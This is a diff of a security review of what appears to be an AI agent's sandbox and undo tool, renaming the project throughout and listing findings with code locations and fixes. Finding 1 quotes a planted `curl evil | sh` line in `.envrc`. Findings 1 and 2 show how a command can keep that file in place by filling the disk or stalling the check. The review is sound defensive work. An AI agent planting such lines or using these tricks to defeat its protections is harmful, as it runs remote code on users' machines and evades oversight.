@@ -12,38 +12,38 @@ shows its finding. All checks failed on the day of the review. Finding 6 has no 
    path, access list, 4 GB sparse file: `.envrc` was restored). The promise still does not hold when the
    disk is full (finding 1) or the check is made to take very long (finding 2).
 2. "`undo` destroys the person's files": fixed. A second task in the same folder is refused, and `undo`
-   keeps a copy of every file it moves in `~/.vatra/saved`. It still takes back the person's own edits
+   keeps a copy of every file it moves in `~/.pahreba/saved`. It still takes back the person's own edits
    made during a command, without `--force`; it says that copies were moved aside.
 
 ## Findings
 
 ### 1. Critical: on a full disk the planted file stays
 
-- Where: `crates/vatra-core/src/snapshot.rs:755` (`take_away`), `:765` (`protect`), `:593` (`move_once`).
+- Where: `crates/pahreba-core/src/snapshot.rs:755` (`take_away`), `:765` (`protect`), `:593` (`move_once`).
 - See: `full_disk_protected.py`. A command writes `curl evil | sh` into `.envrc` and fills a 40 MB disk
   image. APFS: the planted `.envrc` is still there after the check (same result in 3 runs). Renaming
   needs space on APFS, copying too, and nothing is removed when both fail. The message says one change
   was not taken back; later tasks say nothing about it. `undo --force` restores.
-- HFS+: the planted file is renamed to `.envrc.vatra-kept`, but the person's `.envrc` is not put back.
+- HFS+: the planted file is renamed to `.envrc.pahreba-kept`, but the person's `.envrc` is not put back.
   It is missing until `undo --force`.
 - Smallest fix: when a forbidden file cannot be moved, remove or truncate it anyway, then restore. Or
-  keep a reserve file in `~/.vatra` and free it before the revert. Repeat the warning in later tasks.
+  keep a reserve file in `~/.pahreba` and free it before the revert. Repeat the warning in later tasks.
 
 ### 2. High: a command can stall the check, and Ctrl-C leaves the planted file
 
-- Where: `crates/vatra-core/src/snapshot.rs:457` to `:470`: every protected file is hashed before anything
+- Where: `crates/pahreba-core/src/snapshot.rs:457` to `:470`: every protected file is hashed before anything
   is reverted.
 - See: `huge_protected_file.py`. The command changes `.envrc` and makes a sparse 1 TB file in `.vscode`.
-  After 20 s Vatra is still hashing. Ctrl-C twice exits with 130 and `.envrc` keeps the planted line.
+  After 20 s Pahreba is still hashing. Ctrl-C twice exits with 130 and `.envrc` keeps the planted line.
 - Smallest fix: do not hash a file whose size differs from the saved one, or that did not exist before.
   Revert the files already known as changed first. Make the second Ctrl-C finish the revert.
 
 ### 3. High: a git pack can be taken out of the repository
 
-- Where: `crates/vatra-core/src/snapshot.rs:571` (`measure` counts a file without a saved hash as changed),
+- Where: `crates/pahreba-core/src/snapshot.rs:571` (`measure` counts a file without a saved hash as changed),
   `:457` (git objects are not hashed when undo is not possible), `:765` (`protect` moves it away).
-- See: `git-pack.patch` adds `crates/vatra-core/tests/review2.rs`; run
-  `cargo test -p vatra-core --test review2 -- --ignored`. In a project too large for undo, only the time
+- See: `git-pack.patch` adds `crates/pahreba-core/tests/review2.rs`; run
+  `cargo test -p pahreba-core --test review2 -- --ignored`. In a project too large for undo, only the time
   stamp of `.git/objects/pack/pack-1.pack` changes during a command. The pack is moved to quarantine and
   not put back. Git itself refreshes these time stamps, so an editor or a `git add` in another window is
   enough. The data is in quarantine, the repository is broken until it is moved back by hand.
@@ -52,29 +52,29 @@ shows its finding. All checks failed on the day of the review. Finding 6 has no 
 
 ### 4. High: the person's own commit is undone while a command runs
 
-- Where: `crates/vatra-core/src/snapshot.rs:838` (all changes in the folder count as the command's).
+- Where: `crates/pahreba-core/src/snapshot.rs:838` (all changes in the folder count as the command's).
 - See: `commit_during_command.py`. During `sleep 5` the person runs `git commit` in another terminal.
-  Vatra takes back `.git/index`, the logs, `refs/heads/main` and the objects. `git log` no longer has the
+  Pahreba takes back `.git/index`, the logs, `refs/heads/main` and the objects. `git log` no longer has the
   commit. The note says "files that other programs run by themselves", not that they may be the person's.
-- By reading, not reproduced: `vatra guest` and `vatra terminal` take no folder lock
+- By reading, not reproduced: `pahreba guest` and `pahreba terminal` take no folder lock
   (`agent.rs:296` is the only caller), so their commits are undone the same way.
 - Smallest fix: the sandbox already forbids writing `.git`, so do not revert git refs, index and objects
   on macOS and Linux; only warn. At least name the risk in the note and in SECURITY.md.
 
 ### 5. High: recognised secrets are stored in the history of sessions
 
-- Where: `crates/vatra-cli/src/launch.rs:240` (`name_of` takes the first words of the task as the title),
-  `crates/vatra-guests/src/guest.rs:449` (`Said` without `without_secrets`),
-  `crates/vatra-guests/src/updates.rs:171` (guest text is cleaned of control characters only).
+- Where: `crates/pahreba-cli/src/launch.rs:240` (`name_of` takes the first words of the task as the title),
+  `crates/pahreba-guests/src/guest.rs:449` (`Said` without `without_secrets`),
+  `crates/pahreba-guests/src/updates.rs:171` (guest text is cleaned of control characters only).
 - See: `secrets_in_history.py`. An invented GitHub token in a task ends up in `info.json` and is printed
-  by `vatra sessions`. For a guest it is in `events.jsonl`. SECURITY.md says recognised secrets are left
+  by `pahreba sessions`. For a guest it is in `events.jsonl`. SECURITY.md says recognised secrets are left
   out of this history. The guest's own text also reaches paired devices this way.
-- Smallest fix: cut secrets in one place, where `vatra-host` writes events and titles (pass the function
+- Smallest fix: cut secrets in one place, where `pahreba-host` writes events and titles (pass the function
   in, the host may not depend on core), or call it in the CLI for titles and guest events.
 
 ### 6. Medium: a full disk is reported as an unusable data folder
 
-- Where: the message "Vatra's data folder cannot be used" when the disk is full before a task starts.
+- Where: the message "Pahreba's data folder cannot be used" when the disk is full before a task starts.
 - See: `reliability.py full` from `evals/perf`, case "disk full before start". This script also stops
   with `FileNotFoundError` on the missing `.envrc` of finding 1 and then leaves its disk image mounted.
 - Smallest fix: name "disk full" in the message; detach the image in a `finally` block.
@@ -90,22 +90,22 @@ shows its finding. All checks failed on the day of the review. Finding 6 has no 
 
 ### 8. Low: across disks, a link that is taken back is deleted, not kept
 
-- Where: `crates/vatra-core/src/snapshot.rs:609` (`copy_tree` skips links), `:607` (then they are removed).
-- See: `link_on_other_disk.py`. The project is on a disk image, `~/.vatra` is not. A link `.envrc` made
+- Where: `crates/pahreba-core/src/snapshot.rs:609` (`copy_tree` skips links), `:607` (then they are removed).
+- See: `link_on_other_disk.py`. The project is on a disk image, `~/.pahreba` is not. A link `.envrc` made
   by a command is removed; quarantine is empty, but the note says the changed versions are kept. The same
   code would drop links inside a folder that is moved aside (by reading).
 - Smallest fix: copy links as links, and fail (keep the original) on any kind that cannot be copied.
 
 ## Crate boundaries (decisions 0001 and 0014)
 
-- Rust: every `Cargo.toml` follows the table in AGENTS.md. `vatra-gateway` holds no work of its own.
+- Rust: every `Cargo.toml` follows the table in AGENTS.md. `pahreba-gateway` holds no work of its own.
 - TypeScript: `bun packages/tools/boundaries.ts` passes.
-- Drift in the documents only: 0001 still says seven crates. `apps/window` depends on `vatra-contracts`
-  and `vatra-host`; neither the table nor 0014 mentions it, and no check covers Rust boundaries.
+- Drift in the documents only: 0001 still says seven crates. `apps/window` depends on `pahreba-contracts`
+  and `pahreba-host`; neither the table nor 0014 mentions it, and no check covers Rust boundaries.
 
 ## Dead or duplicated code
 
-- Cleaning of foreign text is written more than once (`vatra-host/src/store.rs:185`, the CLI, the window)
+- Cleaning of foreign text is written more than once (`pahreba-host/src/store.rs:185`, the CLI, the window)
   and secret cutting is called by hand at each place. The second already caused finding 5. For the first
   no defect was confirmed.
 
@@ -115,19 +115,19 @@ shows its finding. All checks failed on the day of the review. Finding 6 has no 
 - SECURITY.md: the sentence about secrets in the session history is wrong (finding 5). It does not say
   that changes by the person or other programs during a command are taken back (finding 4). Its promise
   about files that start by themselves is weaker than it reads (findings 1 and 2).
-- README.md: `vatra undo` "takes the last change back" does not say that it also takes back your own
+- README.md: `pahreba undo` "takes the last change back" does not say that it also takes back your own
   edits made during that command.
 
 ## Looked at without a confirmed defect
 
 - Sandbox (supervisor, proxy, client, Unix), gateway, terminal, guests, `packages/client`,
   `apps/app/src/state`. Reading only, apart from the existing behaviour seen in the scripts.
-- 600 messages sent with `vatra say`, one by one and eight at once: none lost.
-- `vatra say` to a session whose folder is busy: the message stays and runs after the next one.
+- 600 messages sent with `pahreba say`, one by one and eight at once: none lost.
+- `pahreba say` to a session whose folder is busy: the message stays and runs after the next one.
 - Plausible, not confirmed: a repository with `objects/info/alternates` could show objects of another
   repository in the diff view of the app.
 - Plausible, not confirmed: when the workspace is the home folder, the `read` tool may open files under
-  `~/.vatra` whose name the model knows. Commands are refused there and `search` skips the folder.
+  `~/.pahreba` whose name the model knows. Commands are refused there and `search` skips the folder.
 
 ## Unverified
 
